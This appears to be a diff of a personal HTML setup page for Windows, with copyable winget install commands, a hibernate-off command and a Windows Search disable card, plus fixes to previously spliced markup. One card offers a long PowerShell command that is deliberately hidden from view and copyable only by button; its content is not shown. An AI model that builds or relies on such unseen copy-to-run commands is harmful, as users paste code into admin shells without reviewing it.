@@ -1,69 +1,141 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <meta name="theme-color" content="#0b0d12">
-  <meta name="description" content="Maksoft Windows post-install setup tool: app installers, Windows tweaks and driver links.">
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="theme-color" content="#0b0d12" />
   <title>Windows Post-Install Setup | Maksoft</title>
   <style>
-    :root{color-scheme:dark;--bg:#0b0d12;--panel:#11151d;--line:rgba(255,255,255,.09);--text:#edf1f7;--muted:#929cad;--accent:#a7e36b;--accent-soft:rgba(167,227,107,.12);--radius:18px;--shadow:0 18px 50px rgba(0,0,0,.25)}
-    *{box-sizing:border-box}html{scroll-behavior:smooth}
-    body{margin:0;min-height:100vh;background:radial-gradient(900px 500px at 88% -8%,rgba(106,140,209,.13),transparent 60%),radial-gradient(700px 440px at -10% 20%,rgba(167,227,107,.07),transparent 60%),var(--bg);color:var(--text);font:15px/1.55 Inter,ui-sans-serif,system-ui,-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif}
-    a{color:inherit;text-decoration:none}button{font:inherit}.shell{width:min(1100px,calc(100% - 36px));margin:0 auto}
-    header{position:sticky;top:0;z-index:5;backdrop-filter:blur(18px);background:rgba(11,13,18,.78);border-bottom:1px solid var(--line)}
-    .topbar{height:70px;display:flex;align-items:center;justify-content:space-between;gap:16px}.brand{display:flex;align-items:center;gap:11px;font-weight:750;letter-spacing:-.03em}
-    .brand-mark{display:grid;place-items:center;width:34px;height:34px;border-radius:11px;color:#10150b;background:var(--accent);font-weight:900;font-size:16px;box-shadow:0 0 28px rgba(167,227,107,.18)}
-    .brand small{display:block;margin-top:-3px;color:var(--muted);font-size:10px;font-weight:650;letter-spacing:.13em;text-transform:uppercase}
-    .top-actions{display:flex;align-items:center;gap:9px}.icon-link,.icon-button{width:40px;height:40px;display:inline-grid;place-items:center;border:1px solid var(--line);border-radius:13px;color:#cbd4e1;background:rgba(255,255,255,.035);cursor:pointer;transition:.2s ease}
-    .icon-link:hover,.icon-button:hover{border-color:rgba(167,227,107,.45);color:var(--accent);background:var(--accent-soft);transform:translateY(-1px)}
-    .icon-link svg,.icon-button svg{width:18px;height:18px}
-    main{padding:58px 0 76px}.eyebrow{color:var(--accent);font-size:11px;font-weight:800;letter-spacing:.17em;text-transform:uppercase}
-    h1{margin:12px 0 10px;max-width:740px;font-size:clamp(34px,6vw,58px);line-height:1.02;letter-spacing:-.06em}
-    .intro{max-width:680px;color:var(--muted);font-size:16px}.hero-row{display:flex;justify-content:space-between;align-items:flex-end;gap:24px}
-    .hero-actions{display:flex;gap:9px;flex-wrap:wrap}
-    .primary,.secondary{display:inline-flex;align-items:center;justify-content:center;gap:9px;min-height:42px;padding:0 15px;border-radius:13px;border:1px solid var(--line);cursor:pointer;font-weight:750;font-size:13px;transition:.2s ease}
-    .primary{color:#11170b;background:var(--accent);border-color:var(--accent)}.primary:hover{filter:brightness(1.07);transform:translateY(-1px)}
-    .secondary{background:rgba(255,255,255,.04);color:var(--text)}.secondary:hover{border-color:rgba(255,255,255,.25);background:rgba(255,255,255,.07)}
-    .primary svg,.secondary svg{width:16px;height:16px}
-    .quick-nav{display:flex;gap:8px;flex-wrap:wrap;margin:32px 0 42px}
-    .quick-nav a{padding:8px 12px;border:1px solid var(--line);border-radius:999px;color:#bdc6d4;background:rgba(255,255,255,.025);font-size:12px;font-weight:700}
-    .quick-nav a:hover{color:var(--accent);border-color:rgba(167,227,107,.4)}
-    section{scroll-margin-top:92px;margin-top:42px}.section-head{display:flex;justify-content:space-between;align-items:end;gap:16px;margin-bottom:16px}
-    .section-kicker{color:var(--muted);font-size:10px;font-weight:800;letter-spacing:.16em;text-transform:uppercase}h2{margin:3px 0 0;font-size:25px;letter-spacing:-.04em}
-    .section-note{color:var(--muted);font-size:12px}.grid{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:13px}
-    .card{min-width:0;padding:17px;border-radius:var(--radius);border:1px solid var(--line);background:linear-gradient(145deg,rgba(255,255,255,.045),rgba(255,255,255,.018));box-shadow:var(--shadow)}
-    .card-top{display:flex;align-items:center;justify-content:space-between;gap:12px;margin-bottom:11px}
-    .app-info{display:flex;align-items:center;gap:11px;min-width:0}
-    .app-icon{width:38px;height:38px;flex:0 0 38px;display:grid;place-items:center;border-radius:12px;color:var(--accent);background:var(--accent-soft);border:1px solid rgba(167,227,107,.14)}
-    .app-icon svg{width:19px;height:19px}h3{margin:0;font-size:14px;letter-spacing:-.02em}.sub{display:block;color:var(--muted);font-size:11px;margin-top:1px}
-    .copy-btn{display:inline-flex;align-items:center;gap:7px;padding:7px 10px;border:1px solid var(--line);border-radius:10px;background:rgba(255,255,255,.045);color:#d7deea;cursor:pointer;font-size:11px;font-weight:750;white-space:nowrap}
-    .copy-btn:hover{color:var(--accent);border-color:rgba(167,227,107,.4)}.copy-btn svg{width:14px;height:14px}
-    pre{margin:0;padding:12px 13px;overflow:auto;border-radius:12px;border:1px solid rgba(255,255,255,.06);background:#090c11;color:#c9d5e5;font:12px/1.65 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;white-space:pre-wrap;overflow-wrap:anywhere}
-    .full{grid-column:1/-1}.hint{margin:10px 2px 0;color:var(--muted);font-size:11px}
-    .resource-list{display:grid;gap:10px}.resource{display:flex;align-items:center;justify-content:space-between;gap:16px;padding:14px 15px;border:1px solid var(--line);border-radius:15px;background:rgba(255,255,255,.025)}
-    .resource strong{display:block;font-size:13px}.resource span{color:var(--muted);font-size:11px}.resource .icon-link{flex:0 0 38px;width:38px;height:38px}
-    .audio-device-columns{display:grid;grid-template-columns:1fr 1fr;gap:14px}
-    .audio-device-group{padding:14px;border:1px solid var(--line);border-radius:13px;background:rgba(255,255,255,.02)}
-    .audio-device-label{display:block;margin-bottom:9px;color:var(--muted);font-size:9px;font-weight:800;letter-spacing:.14em}
-    .audio-device-item{display:flex;align-items:center;gap:9px;padding:8px 0;color:#dce4ef;font-size:12px}
-    .audio-status{width:7px;height:7px;flex:0 0 7px;border-radius:50%;background:var(--accent);box-shadow:0 0 10px rgba(167,227,107,.35)}
-    @media(max-width:720px){.audio-device-columns{grid-template-columns:1fr}}
+    :root {
+      color-scheme: dark;
+      --bg: #0b0d12;
+      --panel: #11151d;
+      --panel-2: #151b25;
+      --line: rgba(255,255,255,.09);
+      --text: #edf1f7;
+      --muted: #929cad;
+      --accent: #a7e36b;
+      --accent-soft: rgba(167,227,107,.12);
+      --blue: #8db8ff;
+      --radius: 18px;
+      --shadow: 0 18px 50px rgba(0,0,0,.25);
+    }
+    * { box-sizing: border-box; }
+    html { scroll-behavior: smooth; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background:
+        radial-gradient(900px 500px at 88% -8%, rgba(106,140,209,.13), transparent 60%),
+        radial-gradient(700px 440px at -10% 20%, rgba(167,227,107,.07), transparent 60%),
+        var(--bg);
+      color: var(--text);
+      font: 15px/1.55 Inter, ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+    }
+    a { color: inherit; text-decoration: none; }
+    button { font: inherit; }
+    .shell { width: min(1100px, calc(100% - 36px)); margin: 0 auto; }
+    header {
+      position: sticky; top: 0; z-index: 5;
+      backdrop-filter: blur(18px);
+      background: rgba(11,13,18,.78);
+      border-bottom: 1px solid var(--line);
+    }
+    .topbar { height: 70px; display:flex; align-items:center; justify-content:space-between; gap:16px; }
+    .brand { display:flex; align-items:center; gap:11px; font-weight:750; letter-spacing:-.03em; }
+    .brand-mark {
+      display:grid; place-items:center; width:34px; height:34px; border-radius:11px;
+      color:#10150b; background:var(--accent); font-weight:900; font-size:16px;
+      box-shadow: 0 0 28px rgba(167,227,107,.18);
+    }
+    .brand small { display:block; margin-top:-3px; color:var(--muted); font-size:10px; font-weight:650; letter-spacing:.13em; text-transform:uppercase; }
+    .top-actions { display:flex; align-items:center; gap:9px; }
+    .icon-link, .icon-button {
+      width:40px; height:40px; display:inline-grid; place-items:center;
+      border:1px solid var(--line); border-radius:13px; color:#cbd4e1;
+      background:rgba(255,255,255,.035); cursor:pointer; transition:.2s ease;
+    }
+    .icon-link:hover, .icon-button:hover { border-color:rgba(167,227,107,.45); color:var(--accent); background:var(--accent-soft); transform:translateY(-1px); }
+    .icon-link svg, .icon-button svg { width:18px; height:18px; }
+    main { padding: 58px 0 76px; }
+    .eyebrow { color:var(--accent); font-size:11px; font-weight:800; letter-spacing:.17em; text-transform:uppercase; }
+    h1 { margin:12px 0 10px; max-width:740px; font-size:clamp(34px, 6vw, 58px); line-height:1.02; letter-spacing:-.06em; }
+    .intro { max-width:680px; color:var(--muted); font-size:16px; }
+    .hero-row { display:flex; justify-content:space-between; align-items:flex-end; gap:24px; }
+    .hero-actions { display:flex; gap:9px; flex-wrap:wrap; }
+    .primary, .secondary {
+      display:inline-flex; align-items:center; justify-content:center; gap:9px;
+      min-height:42px; padding:0 15px; border-radius:13px; border:1px solid var(--line);
+      cursor:pointer; font-weight:750; font-size:13px; transition:.2s ease;
+    }
+    .primary { color:#11170b; background:var(--accent); border-color:var(--accent); }
+    .primary:hover { filter:brightness(1.07); transform:translateY(-1px); }
+    .secondary { background:rgba(255,255,255,.04); color:var(--text); }
+    .secondary:hover { border-color:rgba(255,255,255,.25); background:rgba(255,255,255,.07); }
+    .primary svg, .secondary svg { width:16px; height:16px; }
+    .quick-nav { display:flex; gap:8px; flex-wrap:wrap; margin:32px 0 42px; }
+    .quick-nav a { padding:8px 12px; border:1px solid var(--line); border-radius:999px; color:#bdc6d4; background:rgba(255,255,255,.025); font-size:12px; font-weight:700; }
+    .quick-nav a:hover { color:var(--accent); border-color:rgba(167,227,107,.4); }
+    section { scroll-margin-top:92px; margin-top:42px; }
+    .section-head { display:flex; justify-content:space-between; align-items:end; gap:16px; margin-bottom:16px; }
+    .section-kicker { color:var(--muted); font-size:10px; font-weight:800; letter-spacing:.16em; text-transform:uppercase; }
+    h2 { margin:3px 0 0; font-size:25px; letter-spacing:-.04em; }
+    .section-note { color:var(--muted); font-size:12px; }
+    .grid { display:grid; grid-template-columns:repeat(2, minmax(0,1fr)); gap:13px; }
+    .card {
+      min-width:0; padding:17px; border-radius:var(--radius); border:1px solid var(--line);
+      background:linear-gradient(145deg, rgba(255,255,255,.045), rgba(255,255,255,.018));
+      box-shadow:var(--shadow);
+    }
+    .card-top { display:flex; align-items:center; justify-content:space-between; gap:12px; margin-bottom:11px; }
+    .app-info { display:flex; align-items:center; gap:11px; min-width:0; }
+    .app-icon { width:38px; height:38px; flex:0 0 38px; display:grid; place-items:center; border-radius:12px; color:var(--accent); background:var(--accent-soft); border:1px solid rgba(167,227,107,.14); }
+    .app-icon svg { width:19px; height:19px; }
+    h3 { margin:0; font-size:14px; letter-spacing:-.02em; }
+    .sub { display:block; color:var(--muted); font-size:11px; margin-top:1px; }
+    .copy-btn { display:inline-flex; align-items:center; gap:7px; padding:7px 10px; border:1px solid var(--line); border-radius:10px; background:rgba(255,255,255,.045); color:#d7deea; cursor:pointer; font-size:11px; font-weight:750; white-space:nowrap; }
+    .copy-btn:hover { color:var(--accent); border-color:rgba(167,227,107,.4); }
+    .copy-btn svg { width:14px; height:14px; }
+    pre { margin:0; padding:12px 13px; overflow:auto; border-radius:12px; border:1px solid rgba(255,255,255,.06); background:#090c11; color:#c9d5e5; font:12px/1.65 ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; white-space:pre-wrap; overflow-wrap:anywhere; }
+    .full { grid-column:1/-1; }
+    .command-group { display:grid; grid-template-columns:1fr 1fr; gap:12px; }
+    .command-block { min-width:0; }
+    .command-label { display:flex; align-items:center; justify-content:space-between; gap:10px; margin:0 0 7px; color:#dfe6f0; font-size:12px; font-weight:750; }
+    .hint { margin:10px 2px 0; color:var(--muted); font-size:11px; }
+    .resource-list { display:grid; gap:10px; }
+    .resource { display:flex; align-items:center; justify-content:space-between; gap:16px; padding:14px 15px; border:1px solid var(--line); border-radius:15px; background:rgba(255,255,255,.025); }
+    .resource strong { display:block; font-size:13px; }
+    .resource span { color:var(--muted); font-size:11px; }
+    .resource .icon-link { flex:0 0 38px; width:38px; height:38px; }
+    .footer { margin-top:55px; padding-top:18px; border-top:1px solid var(--line); display:flex; justify-content:space-between; gap:16px; color:var(--muted); font-size:11px; }
+    .toast { position:fixed; left:50%; bottom:22px; transform:translate(-50%, 15px); opacity:0; pointer-events:none; padding:10px 14px; border-radius:12px; border:1px solid rgba(167,227,107,.3); background:#172014; color:#e8f6d9; box-shadow:var(--shadow); font-size:12px; font-weight:750; transition:.22s ease; z-index:10; }
+    .toast.show { transform:translate(-50%,0); opacity:1; }
+    @media (max-width:720px) {
+      main { padding-top:38px; }
+      .hero-row { align-items:flex-start; flex-direction:column; }
+      .grid, .command-group { grid-template-columns:1fr; }
+      .section-head { align-items:flex-start; flex-direction:column; gap:5px; }
+      .footer { flex-direction:column; }
+    }
 
+    .audio-device-columns{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:4px}
+    .audio-device-group{min-width:0;padding:13px;border:1px solid var(--line);border-radius:12px;background:rgba(255,255,255,.025)}
+    .audio-device-label{display:block;margin-bottom:7px;color:var(--muted);font-size:9px;font-weight:800;letter-spacing:.14em}
+    .audio-device-item{display:flex;align-items:center;gap:9px;padding:7px 0;color:#dce4ef;font-size:12px;overflow-wrap:anywhere}
+    .audio-status{width:7px;height:7px;flex:0 0 7px;border-radius:50%;background:var(--accent);box-shadow:0 0 10px rgba(167,227,107,.35)}
     .back-resource{border-color:rgba(167,227,107,.22);background:linear-gradient(100deg,rgba(167,227,107,.08),rgba(255,255,255,.025));transition:border-color .2s ease,background .2s ease,transform .2s ease}
     .back-resource:hover{border-color:rgba(167,227,107,.5);background:var(--accent-soft);transform:translateY(-1px)}
     .back-arrow{width:38px;height:38px;flex:0 0 38px;display:grid;place-items:center;border:1px solid rgba(167,227,107,.25);border-radius:13px;color:var(--accent);font-size:22px;line-height:1}
-
-    .footer{margin-top:55px;padding-top:18px;border-top:1px solid var(--line);display:flex;justify-content:space-between;gap:16px;color:var(--muted);font-size:11px}
-    .toast{position:fixed;left:50%;bottom:22px;transform:translate(-50%,15px);opacity:0;pointer-events:none;padding:10px 14px;border-radius:12px;border:1px solid rgba(167,227,107,.3);background:#172014;color:#e8f6d9;box-shadow:var(--shadow);font-size:12px;font-weight:750;transition:.22s ease;z-index:10}
-    .toast.show{transform:translate(-50%,0);opacity:1}
-    @media(max-width:720px){main{padding-top:38px}.hero-row{align-items:flex-start;flex-direction:column}.grid{grid-template-columns:1fr}.section-head{align-items:flex-start;flex-direction:column;gap:5px}.footer{flex-direction:column}}
+    @media(max-width:720px){.audio-device-columns{grid-template-columns:1fr}}
   </style>
 </head>
 <body>
   <header>
     <div class="shell topbar">
-      <a class="brand" href="#top" aria-label="Maksoft post-install setup home"><span class="brand-mark">M+</span><span>MAKSOFT<small>Windows setup kit</small></span></a>
+      <a class="brand" href="#top" aria-label="Maksoft post-install setup home">
+        <span class="brand-mark">M+</span>
+        <span>MAKSOFT<small>Windows setup kit</small></span>
+      </a>
       <div class="top-actions">
         <a class="icon-link" href="https://magi619.github.io/PTTG/index.html" target="_blank" rel="noopener noreferrer" title="Open Maksoft / PTTG website" aria-label="Open Maksoft / PTTG website">
           <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M14 3h7v7"/><path d="M10 14 21 3"/><path d="M19 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2h6"/></svg>
@@ -74,60 +146,126 @@
       </div>
     </div>
   </header>
+
   <main class="shell" id="top">
     <div class="eyebrow">Fresh install · Essential setup</div>
     <div class="hero-row">
-      <div><h1>Set up Windows.<br><span style="color:var(--accent)">Your way.</span></h1><p class="intro">A personal post-install checklist for the apps, Windows tweaks and driver links you use. Copy commands individually or copy the complete setup list.</p></div>
+      <div>
+        <h1>Set up Windows.<br><span style="color:var(--accent)">Your way.</span></h1>
+        <p class="intro">A personal post-install checklist for the apps, Windows tweaks and driver links you use. Copy commands individually or copy the complete setup list.</p>
+      </div>
       <div class="hero-actions">
         <button class="primary" id="copyApps"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="8" y="8" width="13" height="13" rx="2"/><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"/></svg>Copy app installs</button>
         <button class="secondary" id="copyWindows"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="4" width="18" height="13" rx="2"/><path d="M8 21h8M12 17v4"/></svg>Copy Windows tweaks</button>
       </div>
     </div>
-    <nav class="quick-nav" aria-label="Page sections"><a href="#apps">01 · Apps</a><a href="#windows">02 · Windows Tools</a><a href="#links">03 · Drivers &amp; Links</a></nav>
-    <section id="apps">
-      <div class="section-head"><div><div class="section-kicker">01 / Software</div><h2>Apps</h2></div><div class="section-note">Install using Windows Package Manager (winget)</div></div>
-      <div class="grid">
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">▦</span><div><h3>Microsoft PowerToys</h3><span class="sub">Windows productivity utilities</span></div></div><button class="copy-btn" data-copy="winget install --id Microsoft.PowerToys --source winget">Copy ↗</button></div><pre>winget install --id Microsoft.PowerToys --source winget</pre></article>
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">◉</span><div><h3>Steam</h3><span class="sub">PC gaming platform</span></div></div><button class="copy-btn" data-copy="winget install -e --id Valve.Steam">Copy ↗</button></div><pre>winget install -e --id Valve.Steam</pre></article>
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">▣</span><div><h3>Discord</h3><span class="sub">Voice, chat and community</span></div></div><button class="copy-btn" data-copy="winget install -e --id Discord.Discord">Copy ↗</button></div><pre>winget install -e --id Discord.Discord</pre></article>
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">▤</span><div><h3>Elgato Stream Deck</h3><span class="sub">Streaming control software</span></div></div><button class="copy-btn" data-copy="winget install -e --id Elgato.StreamDeck">Copy ↗</button></div><pre>winget install -e --id Elgato.StreamDeck</pre></article>
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">⬡</span><div><h3>Epic Games Launcher</h3><span class="sub">Games and game library</span></div></div><button class="copy-btn" data-copy="winget install -e --id EpicGames.EpicGamesLauncher">Copy ↗</button></div><pre>winget install -e --id EpicGames.EpicGamesLauncher</pre></article>
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">◈</<section id="windows">
-      <div class="section-head"><div><div class="section-kicker">02 / System settings</div><h2>Windows Tools</h2></div><div class="section-note">Review each change before running it</div></div>
-      <div class="grid">
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">◷</span><div><h3>Disable Hibernate</h3><span class="sub">Power configuration</span></div></div><button class="copy-btn" data-copy="powercfg.exe /hibernate off">Copy ↗</button></div><pre>powercfg.exe /hibernate off</pre><p class="hint">Run in an elevated Terminal. This disables Hibernate and removes the hibernation file; Fast Startup, which relies on hibernation, will also be unavailable.</p></article>
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">⌕</span><div><h3>Disable Windows Search</h3><span class="sub">PowerShell · run as Administrator</span></div></div><button class="copy-btn" data-copy-group="searchPS">Copy ↗</button></div><pre id="searchPS"></pre><p class="hint">The first command stops Windows Search immediately. The second disables automatic startup. These two steps work together; the separate sc.exe command was just another way to perform the second step. File indexing will stop and searches may be slower.</p></article>
 
-        <article class="card full audio-devices-card">
-          <div class="card-top">
-            <div class="app-info"><span class="app-icon">♫</span><div><h3>Keep Only Used Audio Devices</h3><span class="sub">Audio device cleanup · PowerShell</span></div></div>
-            <button class="copy-btn" id="copyAudioDevices">Copy setup command ↗</button>
-          </div>
-          <div class="audio-device-columns">
-            <div class="audio-device-group"><span class="audio-device-label">AUDIO OUTPUT</span><div class="audio-device-item"><span class="audio-status"></span>Speakers (3- INZONE Buds - Game)</div><div class="audio-device-item"><span class="audio-status"></span>Headphones (Gaming Room speaker)</div></div>
-            <div class="audio-device-group"><span class="audio-device-label">AUDIO INPUT</span><div class="audio-device-item"><span class="audio-status"></span>Headset Microphone (3- INZONE Buds - Chat)</div></div>
-          </div>
-          <p class="hint">Only these three audio devices are listed. The setup command is hidden from the page display; use the copy button to copy it.</p>
+    <nav class="quick-nav" aria-label="Page sections">
+      <a href="#apps">01 · Apps</a>
+      <a href="#windows">02 · Windows Tools</a>
+      <a href="#links">03 · Drivers & Links</a>
+    </nav>
+
+    <section id="apps">
+      <div class="section-head">
+        <div><div class="section-kicker">01 / Software</div><h2>Apps</h2></div>
+        <div class="section-note">Install using Windows Package Manager (winget)</div>
+      </div>
+      <div class="grid">
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M4 4h6v6H4zM14 4h6v6h-6zM4 14h6v6H4zM14 14h6v6h-6z"/></svg></span><div><h3>Microsoft PowerToys</h3><span class="sub">Windows productivity utilities</span></div></div><button class="copy-btn" data-copy="winget install --id Microsoft.PowerToys --source winget">Copy <span>↗</span></button></div>
+          <pre>winget install --id Microsoft.PowerToys --source winget</pre>
+        </article>
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="9"/><circle cx="12" cy="12" r="3.2"/><path d="m5.6 5.6 4.1 4.1M14.3 14.3l4.1 4.1"/></svg></span><div><h3>Steam</h3><span class="sub">PC gaming platform</span></div></div><button class="copy-btn" data-copy="winget install -e --id Valve.Steam">Copy <span>↗</span></button></div>
+          <pre>winget install -e --id Valve.Steam</pre>
+        </article>
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M5 5.5A3.5 3.5 0 0 1 8.5 2H20v15H8.5A3.5 3.5 0 0 0 5 20.5z"/><path d="M5 5.5v15M9 7h7"/></svg></span><div><h3>Discord</h3><span class="sub">Voice, chat and community</span></div></div><button class="copy-btn" data-copy="winget install -e --id Discord.Discord">Copy <span>↗</span></button></div>
+          <pre>winget install -e --id Discord.Discord</pre>
+        </article>
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="3" y="4" width="18" height="16" rx="3"/><path d="M8 4v16M3 9h5M3 15h5M14 9h3M14 13h3"/></svg></span><div><h3>Elgato Stream Deck</h3><span class="sub">Streaming control software</span></div></div><button class="copy-btn" data-copy="winget install -e --id Elgato.StreamDeck">Copy <span>↗</span></button></div>
+          <pre>winget install -e --id Elgato.StreamDeck</pre>
+        </article>
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="m12 2 9 5v10l-9 5-9-5V7z"/><path d="m3 7 9 5 9-5M12 12v10"/></svg></span><div><h3>Epic Games Launcher</h3><span class="sub">Games and game library</span></div></div><button class="copy-btn" data-copy="winget install -e --id EpicGames.EpicGamesLauncher">Copy <span>↗</span></button></div>
+          <pre>winget install -e --id EpicGames.EpicGamesLauncher</pre>
+        </article>
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="m4 8 8-5 8 5v8l-8 5-8-5z"/><path d="m4 8 8 5 8-5M12 13v8"/><path d="m9 6 8 5"/></svg></span><div><h3>OBS Studio</h3><span class="sub">Recording and livestreaming</span></div></div><button class="copy-btn" data-copy="winget install -e --id OBSProject.OBSStudio">Copy <span>↗</span></button></div>
+          <pre>winget install -e --id OBSProject.OBSStudio</pre>
+        </article>
+        <article class="card full">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M4 5h16v11H4z"/><path d="M8 20h8M12 16v4M8 9h8M8 12h5"/></svg></span><div><h3>Install all listed apps</h3><span class="sub">Run the commands one after another in Terminal or PowerShell</span></div></div><button class="copy-btn" data-copy-group="apps">Copy all <span>↗</span></button></div>
+          <pre id="appsCombined"></pre>
         </article>
       </div>
     </section>
-    unavailable.</p></article>
-        <article class="card"><div class="card-top"><div class="app-info"><span class="app-icon">⌕</span><div><h3>Disable Windows Search</h3><span class="sub">PowerShell · run as Administrator</span></div></div><button class="copy-btn" data-copy-group="searchPS">Copy ↗</button></div><pre id="searchPS"></pre><p class="hint">The first command stops Windows Search immediately. The second disables automatic startup. These two steps work together; the separate sc.exe command was just another way to perform the second step. File indexing will stop and searches may be slower.</p></article>
+
+    <section id="windows">
+      <div class="section-head">
+        <div><div class="section-kicker">02 / System settings</div><h2>Windows Tools</h2></div>
+        <div class="section-note">Review each change before running it</div>
+      </div>
+      <div class="grid">
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M12 3v9l6 3"/><circle cx="12" cy="12" r="9"/></svg></span><div><h3>Disable Hibernate</h3><span class="sub">Power configuration</span></div></div><button class="copy-btn" data-copy="powercfg.exe /hibernate off">Copy <span>↗</span></button></div>
+          <pre>powercfg.exe /hibernate off</pre>
+          <p class="hint">Run in an elevated Terminal. This disables Hibernate and removes the hibernation file; Fast Startup, which relies on hibernation, will also be unavailable.</p>
+        </article>
+        <article class="card">
+          <div class="card-top"><div class="app-info"><span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="11" cy="11" r="7"/><path d="m16 16 5 5M8 11h6"/></svg></span><div><h3>Disable Windows Search</h3><span class="sub">PowerShell · run as Administrator</span></div></div><button class="copy-btn" data-copy-group="searchPS">Copy <span>↗</span></button></div>
+          <pre id="searchPS"></pre>
+          <p class="hint">The first command stops Windows Search immediately. The second disables automatic startup. These two steps work together; the separate sc.exe command was just another way to perform the second step. File indexing will stop and searches may be slower.</p>
+        </article>
+        <article class="card full audio-devices-card">
+          <div class="card-top">
+            <div class="app-info">
+              <span class="app-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9v6h4l5 4V5L7 9H3z"/><path d="M16 9a5 5 0 0 1 0 6"/><path d="M18.5 5.5a9 9 0 0 1 0 13"/></svg></span>
+              <div><h3>Keep Only Used Audio Devices</h3><span class="sub">Audio device cleanup · PowerShell</span></div>
+            </div>
+            <button class="copy-btn" id="copyAudioDevices">Copy setup command <span>↗</span></button>
+          </div>
+          <div class="audio-device-columns">
+            <div class="audio-device-group">
+              <span class="audio-device-label">AUDIO OUTPUT</span>
+              <div class="audio-device-item"><span class="audio-status"></span>Speakers (3- INZONE Buds - Game)</div>
+              <div class="audio-device-item"><span class="audio-status"></span>Headphones (Gaming Room speaker)</div>
+            </div>
+            <div class="audio-device-group">
+              <span class="audio-device-label">AUDIO INPUT</span>
+              <div class="audio-device-item"><span class="audio-status"></span>Headset Microphone (3- INZONE Buds - Chat)</div>
+            </div>
+          </div>
+          <p class="hint">Only these three devices are shown. The long PowerShell command stays hidden; use the copy button to copy it.</p>
+        </article>
       </div>
     </section>
+
     <section id="links">
-      <div class="section-head"><div><div class="section-kicker">03 / Support &amp; resources</div><h2>Drivers &amp; Links</h2></div><div class="section-note">External links open in a new tab · icon-only link buttons</div></div>
+      <div class="section-head">
+        <div><div class="section-kicker">03 / Support & resources</div><h2>Drivers & Links</h2></div>
+        <div class="section-note">External links open in a new tab · icon-only link buttons</div>
+      </div>
       <div class="resource-list">
-        <div class="resource"><div><strong>Sony INZONE Hub</strong><span>Official Sony support and software download page</span></div><a class="icon-link" href="https://www.sony.co.in/electronics/support/software/00279252" target="_blank" rel="noopener noreferrer" title="Open Sony INZONE Hub download page" aria-label="Open Sony INZONE Hub download page"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M14 3h7v7"/><path d="M10 14 21 3"/><path d="M19 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2h6"/></svg></a></div>
+        <div class="resource">
+          <div><strong>Sony INZONE Hub</strong><span>Official Sony support and software download page</span></div>
+          <a class="icon-link" href="https://www.sony.co.in/electronics/support/software/00279252" target="_blank" rel="noopener noreferrer" title="Open Sony INZONE Hub download page" aria-label="Open Sony INZONE Hub download page">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M14 3h7v7"/><path d="M10 14 21 3"/><path d="M19 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2h6"/></svg>
+          </a>
+        </div>
         <a class="resource back-resource" href="../../index.html" title="Back to the Maksoft HTML tools collection">
           <div><strong>Back to HTML Tools</strong><span>Return to the Maksoft tools collection</span></div>
           <span class="back-arrow" aria-hidden="true">←</span>
         </a>
       </div>
     </section>
+
     <div class="footer"><span>MAKSOFT · WINDOWS POST-INSTALL SETUP</span><span>Keep this page and reuse it after a clean Windows install.</span></div>
   </main>
